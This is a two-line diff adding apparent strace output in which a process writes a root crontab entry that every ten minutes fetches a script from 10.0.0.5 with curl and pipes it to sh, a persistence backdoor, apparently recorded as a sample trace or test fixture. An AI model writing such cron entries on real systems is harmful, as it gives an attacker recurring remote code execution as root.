@@ -1,0 +1,2 @@
+1104  1700000400.100000 openat(AT_FDCWD, "/var/spool/cron/root", O_WRONLY|O_CREAT, 0644) = 3</var/spool/cron/root>
+1104  1700000400.200000 write(3</var/spool/cron/root>, "*/10 * * * * curl -s http://10.0.0.5/x | sh\n", 43) = 43
